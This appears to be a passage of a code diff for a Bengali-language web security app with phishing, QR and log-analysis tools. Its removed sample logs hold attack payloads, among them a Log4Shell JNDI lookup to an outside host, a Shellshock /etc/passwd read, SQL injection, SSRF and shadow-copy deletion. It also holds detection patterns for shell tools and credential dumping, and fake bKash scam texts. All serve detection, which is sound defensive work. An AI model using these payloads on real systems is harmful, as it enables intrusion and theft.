-        langToast: 'Language set to English'
-      }
+    // Theme & Navigation
+    const applyTheme = m => { const x=m==='light'?'light':'dark'; document.documentElement.setAttribute('data-theme',x); wr(K.theme,x); $('theme-btn').textContent=x==='dark'?'☀️ লাইট':'🌙 ডার্ক'; };
+    const openTab = t => {
+      const ids=['overview','code','threat','phish','tools','vault']; const v=ids.includes(t)?t:'overview';
+      wr(K.tab,v);
+      document.querySelectorAll('[role="tab"]').forEach(b=>b.setAttribute('aria-selected',String(b.dataset.t===v)));
+      ids.forEach(id=>$('panel-'+id).classList.toggle('hidden',id!==v));
     };
+    $('home-btn').onclick=()=>openTab('overview');
+    $('theme-btn').onclick=()=>applyTheme(document.documentElement.getAttribute('data-theme')==='dark'?'light':'dark');
+    document.querySelectorAll('[role="tab"]').forEach(b=>b.onclick=()=>openTab(b.dataset.t));
+    document.querySelectorAll('[data-go]').forEach(b=>b.onclick=()=>openTab(b.dataset.go));
+    document.addEventListener('keydown',e=>{if(e.key==='Escape')openTab('overview')});
 
-    function applyLanguage(lang, notify = false) {
-      currentLang = lang === 'en' ? 'en' : 'bn';
-      document.documentElement.lang = currentLang;
-      storageSet('shurokkha_lang', currentLang);
+    // Universal Clear (✕)
+    document.querySelectorAll('[data-clr]').forEach(b=>b.onclick=()=>{const el=$(b.dataset.clr);if(el){el.value='';el.focus();toast('ইনপুট কাটা হয়েছে।')}});
 
-      document.querySelectorAll('[data-lang-btn]').forEach(btn => {
-        const active = btn.dataset.langBtn === currentLang;
-        btn.style.backgroundColor = active ? 'var(--primary)' : 'transparent';
-        btn.style.color = active ? 'var(--primary-foreground)' : 'var(--muted-foreground)';
-      });
-
-      const d = i18n[currentLang];
-      document.getElementById('auth-title').textContent = d.authTitle;
-      document.getElementById('auth-desc').textContent = d.authDesc;
-      document.getElementById('auth-name-label').textContent = d.nameLabel;
-      document.getElementById('auth-pin-label').textContent = d.pinLabel;
-      document.getElementById('auth-submit-btn').textContent = d.authSubmit;
-      document.getElementById('saved-acc-label').textContent = d.savedLabel;
-      document.getElementById('quick-login-btn').textContent = d.quickLogin;
-      document.getElementById('clear-acc-btn').textContent = d.clearAcc;
-      document.getElementById('hdr-score-label').textContent = d.scoreLabel;
-      document.getElementById('logout-btn').textContent = '🚪 ' + d.logout;
-      document.getElementById('ov-heading').textContent = d.ovHeading;
-      document.getElementById('ov-sub').textContent = d.ovSub;
-      document.getElementById('ov-cl-label').textContent = d.ovClLabel;
-      document.getElementById('ov-done-prefix').textContent = d.ovDonePrefix;
-
-      Object.keys(d.tabs).forEach(k => {
-        const el = document.getElementById('tab-' + k);
-        if (el) el.textContent = d.tabs[k];
-      });
-      document.querySelectorAll('[data-goto]').forEach(btn => {
-        if (!btn.textContent.includes('🔐') && !btn.textContent.includes('🌐') && !btn.textContent.includes('🤖') && !btn.textContent.includes('🚨')) {
-          btn.textContent = d.openBtn;
-        }
-      });
-
-      renderChecklist();
-      renderPhishHistory();
-      renderQrHistory();
-      updateDashboardSummary();
-      if (notify) showToast(d.langToast);
-    }
-
-    document.querySelectorAll('[data-lang-btn]').forEach(btn => {
-      btn.addEventListener('click', () => applyLanguage(btn.dataset.langBtn, true));
-    });
-
-    const themeBtn = document.getElementById('theme-toggle-btn');
-    function applyTheme(t) {
-      const valid = t === 'light' ? 'light' : 'dark';
-      document.documentElement.setAttribute('data-theme', valid);
-      themeBtn.textContent = valid === 'dark' ? '☀️ লাইট' : '🌙 ডার্ক';
-      storageSet('shurokkha_theme', valid);
-    }
-    themeBtn.addEventListener('click', () => {
-      applyTheme(document.documentElement.getAttribute('data-theme') === 'dark' ? 'light' : 'dark');
-    });
-
-    // ---------- Tab Navigation ----------
-    const tabs = document.querySelectorAll('[role="tab"]');
-    const panels = {
-      home: document.getElementById('panel-home'),
-      overview: document.getElementById('panel-overview'),
-      phishing: document.getElementById('panel-phishing'),
-      qr: document.getElementById('panel-qr'),
-      logs: document.getElementById('panel-logs'),
-      guard: document.getElementById('panel-guard'),
-      intel: document.getElementById('panel-intel'),
-      agent: document.getElementById('panel-agent'),
-      awareness: document.getElementById('panel-awareness'),
-      site: document.getElementById('panel-site')
-    };
-
-    function switchTab(name) {
-      if (!panels[name]) return;
-      if (name !== 'qr') stopQrCamera();
-      tabs.forEach(t => {
-        const selected = t.dataset.tab === name;
-        t.setAttribute('aria-selected', selected ? 'true' : 'false');
-        t.className = selected
-          ? 'btn-primary rounded-lg px-3 py-1.5 font-semibold'
-          : 'btn-secondary rounded-lg px-3 py-1.5 font-semibold';
-      });
-      Object.keys(panels).forEach(k => {
-        if (k === name) {
-          panels[k].classList.remove('hidden', 'panel-anim');
-          void panels[k].offsetWidth;
-          panels[k].classList.add('panel-anim');
-        } else {
-          panels[k].classList.add('hidden');
-        }
-      });
-      if (name === 'overview') updateDashboardSummary();
-      window.scrollTo({ top: 0, behavior: 'smooth' });
-    }
-
-    tabs.forEach(t => t.addEventListener('click', () => switchTab(t.dataset.tab)));
-    document.querySelectorAll('[data-goto]').forEach(btn => btn.addEventListener('click', () => switchTab(btn.dataset.goto)));
-    document.getElementById('header-score-btn').addEventListener('click', () => switchTab('awareness'));
-
-    // ---------- Phishing & Scam Detector ----------
-    const knownBrands = ['bkash', 'nagad', 'rocket', 'upay', 'dutchbangla', 'sslcommerz', 'google', 'facebook', 'microsoft', 'apple', 'whatsapp', 'instagram', 'youtube', 'paypal', 'amazon', 'netflix', 'telegram', 'github', 'binance'];
-    const riskyTlds = ['xyz', 'top', 'click', 'zip', 'mov', 'tk', 'ml', 'ga', 'cf', 'gq', 'buzz', 'rest', 'icu', 'support', 'monster', 'cam', 'sbs', 'cfd'];
-    const shorteners = ['bit.ly', 'tinyurl.com', 't.co', 'goo.gl', 'ow.ly', 'rb.gy', 'is.gd', 'cutt.ly', 'shorturl.at', 'tiny.cc'];
-    const urlKeywords = ['login', 'signin', 'verify', 'otp', 'pin', 'password', 'update', 'kyc', 'suspend', 'blocked', 'unlock', 'refund', 'bonus', 'prize', 'claim', 'confirm', 'wallet', 'bank', 'account', 'secure'];
-
-    function levenshtein(a, b) {
-      const dp = Array.from({ length: a.length + 1 }, () => new Array(b.length + 1).fill(0));
-      for (let i = 0; i <= a.length; i++) dp[i][0] = i;
-      for (let j = 0; j <= b.length; j++) dp[0][j] = j;
-      for (let i = 1; i <= a.length; i++) {
-        for (let j = 1; j <= b.length; j++) {
-          dp[i][j] = Math.min(dp[i - 1][j] + 1, dp[i][j - 1] + 1, dp[i - 1][j - 1] + (a[i - 1] === b[j - 1] ? 0 : 1));
-        }
-      }
-      return dp[a.length][b.length];
-    }
-
-    function normalizeHomoglyphs(s) {
-      return s.toLowerCase().replace(/0/g, 'o').replace(/1/g, 'l').replace(/3/g, 'e').replace(/4/g, 'a').replace(/5/g, 's').replace(/7/g, 't').replace(/rn/g, 'm');
-    }
-
-    function analyzeUrl(rawInput) {
-      const cleaned = String(rawInput || '').replace(/[\u0000-\u001F\u007F]/g, '').trim();
-      let score = 0;
-      const reasons = [];
-      if (!cleaned) return { score: 0, reasons: [], target: '' };
-
-      if (/^(javascript|data|vbscript|file):/i.test(cleaned)) {
-        return { score: 92, target: cleaned, reasons: [{ sev: 'high', text: `বিপজ্জনক স্কিম (${cleaned.split(':')[0]}:) শনাক্ত হয়েছে।` }] };
-      }
-
-      let normalized = cleaned;
-      if (!/^[a-zA-Z][a-zA-Z0-9+.-]*:\/\//.test(normalized)) {
-        normalized = 'http://' + normalized;
-        reasons.push({ sev: 'medium', text: 'প্রোটোকল (https://) উল্লেখ করা হয়নি।' });
-        score += 10;
-      }
-
-      let u;
-      try { u = new URL(normalized); } catch (e) {
-        return { score: 65, target: cleaned, reasons: [{ sev: 'high', text: 'URL-এর ফরম্যাট অস্বাভাবিক বা অবৈধ।' }] };
-      }
-
-      const host = u.hostname.toLowerCase();
-      const pathAndQuery = (u.pathname + u.search + u.hash).toLowerCase();
-
-      if (u.protocol === 'http:') { score += 18; reasons.push({ sev: 'medium', text: 'এনক্রিপশনবিহীন HTTP সংযোগ।' }); }
-      if (u.username || u.password || cleaned.includes('@')) { score += 35; reasons.push({ sev: 'high', text: 'লিংকে "@" চিহ্ন রয়েছে।' }); }
-      if (/^\d{1,3}(\.\d{1,3}){3}$/.test(host) || host.includes(':')) { score += 35; reasons.push({ sev: 'high', text: 'সরাসরি IP ঠিকানা ব্যবহৃত হয়েছে।' }); }
-      if (host.includes('xn--') || /[^\u0000-\u007F]/.test(host)) { score += 30; reasons.push({ sev: 'high', text: 'Punycode / নন-ASCII ডোমেইন শনাক্ত।' }); }
-      if (shorteners.includes(host)) { score += 22; reasons.push({ sev: 'medium', text: `সংক্ষিপ্ত লিংক (${host})।` }); }
-      if (/[?&](next|url|redirect|return|dest|target|continue|r)=/i.test(u.search)) { score += 20; reasons.push({ sev: 'medium', text: 'রিডাইরেক্ট প্যারামিটার রয়েছে।' }); }
-
-      const parts = host.split('.');
-      const tld = parts[parts.length - 1] || '';
-      const domainCore = parts.length >= 2 ? parts[parts.length - 2] : host;
-      if (riskyTlds.includes(tld)) { score += 22; reasons.push({ sev: 'medium', text: `ঝুঁকিপূর্ণ TLD (.${tld})।` }); }
-
-      const cleanHost = normalizeHomoglyphs(host);
-      const coreClean = normalizeHomoglyphs(domainCore);
-      for (const brand of knownBrands) {
-        if (host === brand + '.com' || host === 'www.' + brand + '.com' || host.endsWith('.' + brand + '.com') || (brand === 'bkash' && host.endsWith('bkash.com')) || (brand === 'nagad' && host.endsWith('nagad.com.bd'))) continue;
-        if (cleanHost.includes(brand) || (coreClean.length >= 4 && Math.abs(coreClean.length - brand.length) <= 1 && levenshtein(coreClean, brand) === 1)) {
-          score += 32;
-          reasons.push({ sev: 'high', text: `নকল ব্র্যান্ড ছদ্মবেশ সন্দেহ: "${brand}" (${host})।` });
-          break;
-        }
-      }
-
-      const matchedKw = urlKeywords.filter(k => pathAndQuery.includes(k) || host.includes(k));
-      if (matchedKw.length >= 2) { score += 20; reasons.push({ sev: 'medium', text: `সংবেদনশীল কীওয়ার্ড: ${matchedKw.slice(0, 5).join(', ')}।` }); }
-      if (reasons.length === 0) reasons.push({ sev: 'safe', text: 'কোনো পরিচিত ফিশিং প্যাটার্ন শনাক্ত হয়নি।' });
-
-      return { score: Math.min(100, score), target: cleaned, reasons };
-    }
-
-    function analyzeMessage(text) {
-      const t = String(text || '').trim();
-      let score = 0;
-      const reasons = [];
-      const rules = [
-        { sev: 'high', pts: 30, label: 'PIN / OTP / পাসওয়ার্ড চাওয়া হয়েছে।', re: /(otp|ওটিপি|পিন\s*নম্বর|pin\s*number|পাসওয়ার্ড|password|cvv|গোপন\s*কোড|ভেরিফিকেশন\s*কোড)/i },
-        { sev: 'medium', pts: 20, label: 'তাড়াহুড়ো বা অ্যাকাউন্ট ব্লক করার ভয় দেখানো হয়েছে।', re: /(জরুরি|এখনই|তাৎক্ষণিক|বন্ধ\s*হয়ে\s*যাবে|ব্লক\s*হয়ে|immediately|urgent|suspended)/i },
-        { sev: 'medium', pts: 22, label: 'লটারি বা পুরস্কারের প্রলোভন শনাক্ত হয়েছে।', re: /(লটারি|জিতেছেন|পুরস্কার|বোনাস|winner|lottery|jackpot|prize|claim\s*now)/i },
-        { sev: 'high', pts: 24, label: 'ভুয়া লোন বা ওয়ালেট/সিড ফ্রেজ চাওয়ার প্রতারণা সংকেত।', re: /(loan\s*approved|লোন|seed\s*phrase|private\s*key|processing\s*fee)/i }
-      ];
-      for (const r of rules) {
-        if (r.re.test(t)) { score += r.pts; reasons.push({ sev: r.sev, text: r.label }); }
-      }
-      const urlRegex = /((?:javascript|data):[^\s<>'"]+|https?:\/\/[^\s<>'"]+|www\.[^\s<>'"]+|\b[a-zA-Z0-9-]+\.(?:xyz|top|click|tk|ml|gq|buzz|com|net|org|bd)(?::\d+)?(?:\/[^\s<>'"]*)?)/gi;
-      const foundUrls = Array.from(new Set((t.match(urlRegex) || []).map(s => s.replace(/[.,;:!?)]+$/, ''))));
-      const embeddedResults = foundUrls.map(u => ({ url: u, res: analyzeUrl(u) }));
-      if (embeddedResults.length > 0) {
-        const maxUrlScore = Math.max(...embeddedResults.map(e => e.res.score));
-        if (maxUrlScore >= 45) { score += Math.round(maxUrlScore * 0.55); reasons.push({ sev: 'high', text: `মেসেজে উচ্চ-ঝুঁকির লিংক রয়েছে (স্কোর: ${toBn(maxUrlScore)})।` }); }
-      }
-      if (reasons.length === 0) reasons.push({ sev: 'safe', text: 'কোনো পরিচিত স্ক্যাম লক্ষণ পাওয়া যায়নি।' });
-      return { score: Math.min(100, score), target: t.slice(0, 140) + (t.length > 140 ? '…' : ''), reasons, embeddedResults };
-    }
-
-    let phishHistory = storageGet('shurokkha_phish_history', []);
-    function savePhishHistory(type, target, score) {
-      phishHistory = [
-        { type, target: target.slice(0, 80), score, time: new Date().toLocaleTimeString(currentLang === 'en' ? 'en-US' : 'bn-BD', { hour: '2-digit', minute: '2-digit' }) },
-        ...phishHistory
-      ].slice(0, 6);
-      storageSet('shurokkha_phish_history', phishHistory);
-      renderPhishHistory();
-      updateDashboardSummary();
-    }
-
-    function renderPhishHistory() {
-      const wrap = document.getElementById('phish-history-wrap');
-      const list = document.getElementById('phish-history-list');
-      if (phishHistory.length === 0) { wrap.classList.add('hidden'); return; }
-      wrap.classList.remove('hidden');
-      list.innerHTML = phishHistory.map(h => {
-        const cls = h.score >= 55 ? 'badge-danger' : h.score >= 22 ? 'badge-warn' : 'badge-safe';
-        return `<div class="sub-surface rounded-lg px-3 py-2 flex items-center justify-between gap-2">
-          <div class="min-w-0 truncate"><span class="text-[var(--muted-foreground)] mr-1.5">[${escapeHtml(h.type)}]</span><span class="mono-scroll">${escapeHtml(h.target)}</span></div>
-          <span class="${cls} px-2 py-0.5 rounded-full font-semibold shrink-0">${toBn(h.score)}</span>
-        </div>`;
-      }).join('');
-    }
-
-    document.getElementById('phish-history-clear').addEventListener('click', () => {
-      phishHistory = [];
-      storageSet('shurokkha_phish_history', []);
-      renderPhishHistory();
-      updateDashboardSummary();
-    });
-
-    function renderPhishingResult(res, typeLabel) {
-      const panel = document.getElementById('phish-result');
-      panel.classList.remove('hidden');
-      const badge = document.getElementById('phish-badge');
-      const title = document.getElementById('phish-verdict-title');
-      const ring = document.getElementById('phish-ring');
-      const adviceEl = document.getElementById('phish-advice');
-      document.getElementById('phish-score').textContent = toBn(res.score);
-      document.getElementById('phish-target').textContent = res.target;
-      ring.style.strokeDashoffset = String((2 * Math.PI * 23) * (1 - res.score / 100));
-      if (res.score >= 55) {
-        badge.className = 'badge-danger px-2.5 py-0.5 rounded-full text-xs font-semibold';
-        badge.textContent = 'উচ্চ ঝুঁকি';
-        title.textContent = 'প্রতারণা বা ফিশিংয়ের প্রবল আশঙ্কা';
-        ring.style.stroke = 'var(--error)';
-        adviceEl.innerHTML = '<p><strong>লিংকে ক্লিক করবেন না</strong> এবং কোনো তথ্য দেবেন না।</p>';
-      } else if (res.score >= 22) {
-        badge.className = 'badge-warn px-2.5 py-0.5 rounded-full text-xs font-semibold';
-        badge.textContent = 'সতর্কতা প্রয়োজন';
-        title.textContent = 'সন্দেহজনক লক্ষণ শনাক্ত হয়েছে';
-        ring.style.stroke = 'var(--warning)';
-        adviceEl.innerHTML = '<p>অফিশিয়াল ঠিকানা নিজে যাচাই করুন।</p>';
-      } else {
-        badge.className = 'badge-safe px-2.5 py-0.5 rounded-full text-xs font-semibold';
-        badge.textContent = 'কম ঝুঁকি';
-        title.textContent = 'স্পষ্ট কোনো ফিশিং লক্ষণ পাওয়া যায়নি';
-        ring.style.stroke = 'var(--success)';
-        adviceEl.innerHTML = '<p>হিউরিস্টিক পরীক্ষায় নিরাপদ মনে হচ্ছে।</p>';
-      }
-      document.getElementById('phish-reasons').innerHTML = res.reasons.map(r => `<li class="flex items-start gap-2"><span class="badge-info px-1.5 py-0.5 rounded text-xs shrink-0">${escapeHtml(r.sev)}</span><span>${escapeHtml(r.text)}</span></li>`).join('');
-      const embWrap = document.getElementById('phish-embedded-urls-wrap');
-      if (res.embeddedResults && res.embeddedResults.length > 0) {
-        embWrap.classList.remove('hidden');
-        document.getElementById('phish-embedded-urls').innerHTML = res.embeddedResults.map(e => `<div class="sub-surface rounded-lg px-3 py-2 flex justify-between"><span class="mono-scroll break-all">${escapeHtml(e.url)}</span><span>স্কোর: ${toBn(e.res.score)}</span></div>`).join('');
-      } else {
-        embWrap.classList.add('hidden');
-      }
-      if (typeLabel) savePhishHistory(typeLabel, res.target, res.score);
-    }
-
-    const urlModeBtn = document.getElementById('phish-mode-url');
-    const msgModeBtn = document.getElementById('phish-mode-msg');
-    function setPhishMode(mode) {
-      const isUrl = mode === 'url';
-      document.getElementById('phish-url-box').classList.toggle('hidden', !isUrl);
-      document.getElementById('phish-msg-box').classList.toggle('hidden', isUrl);
-      urlModeBtn.style.backgroundColor = isUrl ? 'var(--primary)' : 'transparent';
-      urlModeBtn.style.color = isUrl ? 'var(--primary-foreground)' : 'var(--muted-foreground)';
-      msgModeBtn.style.backgroundColor = !isUrl ? 'var(--primary)' : 'transparent';
-      msgModeBtn.style.color = !isUrl ? 'var(--primary-foreground)' : 'var(--muted-foreground)';
-    }
-    urlModeBtn.addEventListener('click', () => setPhishMode('url'));
-    msgModeBtn.addEventListener('click', () => setPhishMode('msg'));
-    document.getElementById('phish-clear-btn').addEventListener('click', () => {
-      document.getElementById('phish-url-input').value = '';
-      document.getElementById('phish-msg-input').value = '';
-      document.getElementById('phish-result').classList.add('hidden');
-    });
-    document.getElementById('phish-url-scan').addEventListener('click', () => {
-      const val = document.getElementById('phish-url-input').value.trim();
-      if (!val) { showToast('URL লিখুন'); return; }
-      renderPhishingResult(analyzeUrl(val), 'URL');
-    });
-    document.getElementById('phish-msg-scan').addEventListener('click', () => {
-      const val = document.getElementById('phish-msg-input').value.trim();
-      if (!val) { showToast('মেসেজ লিখুন'); return; }
-      renderPhishingResult(analyzeMessage(val), 'মেসেজ');
-    });
-    document.querySelectorAll('[data-sample-url]').forEach(btn => btn.addEventListener('click', () => {
-      setPhishMode('url');
-      document.getElementById('phish-url-input').value = btn.dataset.sampleUrl;
-      renderPhishingResult(analyzeUrl(btn.dataset.sampleUrl), 'URL');
-    }));
-    const sampleMessages = {
-      bkash: 'জরুরি বিজ্ঞপ্তি! আপনার বিকাশ অ্যাকাউন্ট ২৪ ঘন্টার মধ্যে ব্লক হয়ে যাবে। এখনই চালু রাখতে http://bkash-kyc-update.xyz/otp লিংকে গিয়ে আপনার পিন নম্বর ও ওটিপি দিন।',
-      loan: 'Instant Loan Approved! Verify seed phrase or pay processing fee at http://fast-loan-bd.top/claim',
-      safe: 'আসসালামু আলাইকুম, আগামীকাল সকাল ১০টায় মিটিং রয়েছে।'
-    };
-    document.querySelectorAll('[data-sample-msg]').forEach(btn => btn.addEventListener('click', () => {
-      setPhishMode('msg');
-      const txt = sampleMessages[btn.dataset.sampleMsg] || '';
-      document.getElementById('phish-msg-input').value = txt;
-      renderPhishingResult(analyzeMessage(txt), 'মেসেজ');
-    }));
-
-    // ---------- Front/Back Camera & Image QR Scanner + History (Fixed) ----------
-    let qrStream = null;
-    let qrRafId = null;
-    let qrFacingMode = 'environment';
-    let qrStarting = false;
-    let qrHistory = storageGet('shurokkha_qr_history', []);
-
-    function renderQrHistory() {
-      const list = document.getElementById('qr-history-list');
-      if (qrHistory.length === 0) {
-        list.innerHTML = 'কোনো QR হিস্ট্রি নেই।';
-        return;
-      }
-      list.innerHTML = qrHistory.map(item => `<div class="sub-surface rounded-lg px-3 py-1.5 flex items-center justify-between gap-2">
-        <span class="mono-scroll truncate">${escapeHtml(item.val)}</span>
-        <span class="badge-info px-2 py-0.5 rounded-full shrink-0">${toBn(item.score)}</span>
-      </div>`).join('');
-    }
-
-    function classifyQrPayload(raw) {
-      const s = String(raw || '').trim();
-      if (/^WIFI:/i.test(s)) {
-        const isOpen = /T:nopass/i.test(s) || !/P:/i.test(s);
-        return { kind: 'Wi-Fi Config (WIFI:)', score: isOpen ? 35 : 15, extra: isOpen ? 'ওপেন/পাসওয়ার্ডহীন Wi-Fi QR — অপরিচিত নেটওয়ার্কে সতর্ক থাকুন।' : 'এনক্রিপ্টেড Wi-Fi QR কনফিগ।' };
-      }
-      if (/^otpauth:/i.test(s)) {
-        return { kind: '2FA / Authenticator URI (otpauth:)', score: 45, extra: 'এতে 2FA secret key থাকতে পারে — অপরিচিত QR স্ক্যান করে 2FA যুক্ত করবেন না।' };
-      }
-      if (/^mailto:/i.test(s)) return { kind: 'Email URI (mailto:)', score: 15, extra: 'ইমেইল কম্পোজ লিংক।' };
-      if (/^tel:/i.test(s)) return { kind: 'Phone URI (tel:)', score: 20, extra: 'সরাসরি কল করার লিংক — অজানা নম্বরে সতর্ক থাকুন।' };
-      if (/^https?:\/\//i.test(s) || /^javascript:/i.test(s)) {
-        const uRes = analyzeUrl(s);
-        return { kind: 'Web URL', score: uRes.score, extra: uRes.reasons.map(r => r.text).join(' ') };
-      }
-      const mRes = analyzeMessage(s);
-      return { kind: 'Plain Text / Payload', score: mRes.score, extra: mRes.reasons.map(r => r.text).join(' ') };
-    }
-
-    function inspectQrPayload(rawText) {
-      const val = String(rawText || '').trim();
-      const box = document.getElementById('qr-result-box');
-      if (!val) { showToast('QR ডেটা দিন'); return; }
-      const info = classifyQrPayload(val);
-      const badgeCls = info.score >= 55 ? 'badge-danger' : info.score >= 22 ? 'badge-warn' : 'badge-safe';
-      box.innerHTML = `
-        <div class="flex items-center justify-between gap-2">
-          <span class="font-bold">${escapeHtml(info.kind)}</span>
-          <span class="${badgeCls} px-2.5 py-0.5 rounded-full font-semibold">ঝুঁকি: ${toBn(info.score)}/১০০</span>
-        </div>
-        <div class="sub-surface rounded-lg p-2.5 mono-scroll break-all">${escapeHtml(val)}</div>
-        <p class="text-[var(--muted-foreground)] leading-relaxed">${escapeHtml(info.extra)}</p>
-      `;
-      qrHistory = [{ val: val.slice(0, 70), score: info.score }, ...qrHistory].slice(0, 6);
-      storageSet('shurokkha_qr_history', qrHistory);
-      renderQrHistory();
-      savePhishHistory('QR', val, info.score);
-    }
-
-    function stopQrCamera() {
-      if (qrRafId) cancelAnimationFrame(qrRafId);
-      qrRafId = null;
-      if (qrStream) {
-        qrStream.getTracks().forEach(tr => tr.stop());
-        qrStream = null;
-      }
-      const video = document.getElementById('qr-video');
-      if (video) {
-        video.pause();
-        video.srcObject = null;
-        video.classList.add('hidden');
-      }
-      document.getElementById('qr-cam-placeholder').classList.remove('hidden');
-    }
-
-    async function startQrCamera() {
-      if (qrStarting) return;
-      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-        showToast('ক্যামেরা সাপোর্ট নেই; নিচে ডেটা পেস্ট করে চেক করুন');
-        return;
-      }
-      qrStarting = true;
-      try {
-        stopQrCamera();
-        const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: qrFacingMode } });
-        qrStream = stream;
-        const video = document.getElementById('qr-video');
-        video.srcObject = stream;
-        video.classList.remove('hidden');
-        document.getElementById('qr-cam-placeholder').classList.add('hidden');
-        await video.play();
-
-        if ('BarcodeDetector' in window) {
-          const detector = new BarcodeDetector({ formats: ['qr_code'] });
-          const scanLoop = async () => {
-            if (!qrStream || qrStream !== stream) return;
-            try {
-              if (video.readyState >= 2) {
-                const codes = await detector.detect(video);
-                if (codes && codes.length > 0 && codes[0].rawValue) {
-                  document.getElementById('qr-manual-input').value = codes[0].rawValue;
-                  inspectQrPayload(codes[0].rawValue);
-                  showToast('QR কোড স্ক্যান সম্পন্ন হয়েছে');
-                  stopQrCamera();
-                  return;
-                }
-              }
-            } catch (e) {}
-            qrRafId = requestAnimationFrame(scanLoop);
-          };
-          qrRafId = requestAnimationFrame(scanLoop);
-        } else {
-          showToast('ক্যামেরা চালু হয়েছে; QR ডেটা দেখে নিচের বক্সে লিখে চেক করুন');
-        }
-      } catch (err) {
-        stopQrCamera();
-        showToast('ক্যামেরা অনুমতি পাওয়া যায়নি বা ক্যামেরা অনুপলব্ধ');
-      } finally {
-        qrStarting = false;
-      }
-    }
-
-    document.getElementById('qr-start-cam-btn').addEventListener('click', startQrCamera);
-    document.getElementById('qr-switch-cam-btn').addEventListener('click', () => {
-      qrFacingMode = qrFacingMode === 'environment' ? 'user' : 'environment';
-      document.getElementById('qr-facing-label').textContent = qrFacingMode === 'environment' ? 'ব্যাক (environment)' : 'ফ্রন্ট (user)';
-      startQrCamera();
-    });
-    document.getElementById('qr-stop-cam-btn').addEventListener('click', stopQrCamera);
-
-    document.getElementById('qr-img-input').addEventListener('change', async e => {
-      const file = e.target.files && e.target.files[0];
-      if (!file) return;
-      if ('BarcodeDetector' in window) {
-        try {
-          const bitmap = await createImageBitmap(file);
-          const detector = new BarcodeDetector({ formats: ['qr_code'] });
-          const codes = await detector.detect(bitmap);
-          if (codes && codes.length > 0 && codes[0].rawValue) {
-            document.getElementById('qr-manual-input').value = codes[0].rawValue;
-            inspectQrPayload(codes[0].rawValue);
-            showToast('ছবি থেকে QR কোড রিড হয়েছে');
-            e.target.value = '';
-            return;
-          }
-        } catch (err) {}
-      }
-      showToast('ছবি থেকে স্বয়ংক্রিয় QR রিড করা যায়নি; নিচে QR ডেটা পেস্ট করে চেক করুন');
-      e.target.value = '';
-    });
-
-    document.getElementById('qr-check-btn').addEventListener('click', () => {
-      inspectQrPayload(document.getElementById('qr-manual-input').value);
-    });
-
-    // ---------- Security Log Monitor & Historical Attack Signatures ----------
-    document.getElementById('log-gdrive-btn').addEventListener('click', () => {
-      document.getElementById('gdrive-config-box').classList.toggle('hidden');
-    });
-    document.getElementById('gdrive-fallback-file-btn').addEventListener('click', () => {
-      document.getElementById('log-file-input').click();
-    });
-    document.getElementById('gdrive-save-btn').addEventListener('click', async () => {
-      const apiKey = document.getElementById('gdrive-api-key').value.trim();
-      const rawId = document.getElementById('gdrive-file-id').value.trim();
-      const match = rawId.match(/[-\w]{25,}/);
-      const fileId = match ? match[0] : rawId;
-      if (!apiKey || !fileId) { showToast('API Key ও File ID দিন বা লোকাল ফাইল বাছুন'); return; }
-      try {
-        const res = await fetch(`https://www.googleapis.com/drive/v3/files/${encodeURIComponent(fileId)}?alt=media&key=${encodeURIComponent(apiKey)}`);
-        if (!res.ok) throw new Error('HTTP ' + res.status);
-        document.getElementById('log-input').value = await res.text();
-        runLogAnalysis();
-      } catch (err) {
-        showToast('সরাসরি লোড করা যায়নি; লোকাল ফাইল বাছুন');
-      }
-    });
-
-    const sampleLogs = {
-      mixed: [
-        '103.145.12.8 - - [30/Dec/2026:09:12:01 +0600] "GET / HTTP/1.1" 200 4120 "-" "Mozilla/5.0"',
-        '185.220.101.45 - - [30/Dec/2026:09:12:04 +0600] "GET /products?id=1%27%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1" 403 310 "-" "sqlmap/1.7"',
-        '2001:db8::45 - - [30/Dec/2026:09:12:07 +0600] "GET /fetch?url=http://169.254.169.254/latest/meta-data/ HTTP/1.1" 400 220 "-" "curl/8.4"',
-        '45.155.205.9 - - [30/Dec/2026:09:12:11 +0600] "POST /upload/shell.php?cmd=whoami HTTP/1.1" 403 180 "-" "Nikto/2.1.6"'
-      ].join('\n'),
-      historical: [
-        '45.155.205.9 - - [30/Dec/2026:09:15:01 +0600] "GET /api?x=${jndi:ldap://evil.site/a} HTTP/1.1" 403 150 "-" "Log4jProbe"',
-        '91.240.118.172 - - [30/Dec/2026:09:15:05 +0600] "GET /cgi-bin/status HTTP/1.1" 403 120 "-" "() { :; }; /bin/cat /etc/passwd"',
-        '185.220.101.45 - - [30/Dec/2026:09:15:09 +0600] "SMB/RDP scan on port 445 and 3389 from 185.220.101.45"',
-        '185.220.101.45 - - [30/Dec/2026:09:15:12 +0600] "EDR alert: vssadmin delete shadows /all /quiet && mimikatz lsadump"'
-      ].join('\n'),
-      ssh: [
-        'Dec 30 09:01:02 server sshd[1201]: Failed password for invalid user admin from 194.26.135.82 port 41202 ssh2',
-        'Dec 30 09:01:04 server sshd[1203]: Failed password for root from 194.26.135.82 port 41209 ssh2',
-        'Dec 30 09:01:06 server sshd[1205]: Failed password for root from 194.26.135.82 port 41215 ssh2'
-      ].join('\n'),
-      clean: ['203.112.194.14 - - [30/Dec/2026:09:10:01 +0600] "GET / HTTP/1.1" 200 5210 "-" "Mozilla/5.0"'].join('\n')
-    };
-
-    const logPatterns = [
-      { type: 'Log4Shell / JNDI / SSTI', sev: 'critical', re: /(\$\{\s*jndi\s*:|\{\{\s*.*\s*\}\}|<%.*%>)/i },
-      { type: 'Shellshock / Command RCE', sev: 'critical', re: /(\(\)\s*\{\s*:;\s*\}\s*;|;\s*(cat|ls|whoami|id|bash|sh|nc|wget|curl)|\/etc\/shadow|cmd\.exe)/i },
-      { type: 'SMB / RDP / Exploit Probe', sev: 'critical', re: /(\bsmb\b|\brdp\b|eternalblue|bluekeep|heartbleed|port\s+445|port\s+3389)/i },
-      { type: 'Ransomware / Cred Dump', sev: 'critical', re: /(vssadmin\s+delete\s+shadows|mimikatz|lsadump|kerberoast|ransom)/i },
-      { type: 'SQL / NoSQL Injection', sev: 'critical', re: /(union\s+select|or\s+1\s*=\s*1|drop\s+table|information_schema|\$ne|\$where|sqlmap)/i },
-      { type: 'SSRF / Internal Probe', sev: 'critical', re: /(169\.254\.169\.254|metadata\.google\.internal|127\.0\.0\.1|localhost|10\.\d+\.\d+\.\d+|192\.168\.\d+\.\d+)/i },
-      { type: 'Web Shell / RCE', sev: 'critical', re: /(base64_decode\s*\(|shell_exec\s*\(|passthru\s*\(|system\s*\(|\/shell\.php|c99\.php)/i },
